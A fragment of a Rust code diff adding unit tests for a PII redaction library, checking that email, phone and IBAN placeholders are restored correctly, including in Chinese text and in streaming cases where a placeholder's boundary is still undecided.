+            ("[EMAIL_1]/[EMAIL_1]", "ada@example.com/ada@example.com"),
+            (
+                "\u{8bf7}\u{8054}\u{7cfb}[EMAIL_1]\u{3002}\u{8c22}",
+                "\u{8bf7}\u{8054}\u{7cfb}ada@example.com\u{3002}\u{8c22}",
+            ),
+            (
+                "[EMAIL_1]\u{8c22}\u{8c22}",
+                "ada@example.com\u{8c22}\u{8c22}",
+            ),
+            ("IBAN [IBAN_1].", "IBAN DE89 3704 0044 0532 0130 00."),
+        ] {
+            assert_eq!(found.restore(text), want, "{text:?}");
+            crate::fuzz::check_restore(text, want);
+        }
+        // A stream holds a placeholder back until what follows it is
+        // known; a run of local-part characters longer than the span
+        // glues.
+        assert_eq!(found.undecided("Mail [EMAIL_1]"), Some(5));
+        assert_eq!(found.undecided("Mail [EMAIL_1]."), Some(5));
+        assert_eq!(found.undecided("Mail [EMAIL_1]. "), None);
+        assert_eq!(found.undecided("Mail [EMAIL_1];;"), Some(5));
+        assert_eq!(found.undecided("Mail [EMAIL_1]x"), None);
+        assert_eq!(found.undecided("Mail [EMAIL_1]\\"), Some(5));
+        assert_eq!(found.undecided("Mail [EMAIL_1]&#4"), Some(5));
+        assert_eq!(found.undecided("Mail [EMAIL_1] &#4"), None);
+        assert_eq!(found.undecided("Mail [PHONE_1]\\&com"), Some(5));
+        let long = format!("[IBAN_1]{}", ";".repeat(GLUE_SPAN + 1));
+        assert_eq!(found.undecided(&long), None);
+        assert_eq!(found.restore_piece("", &long, false), long);
+        assert_eq!(found.restore_piece("", "[EMAIL_1]", false), "[EMAIL_1]");
     }
 }
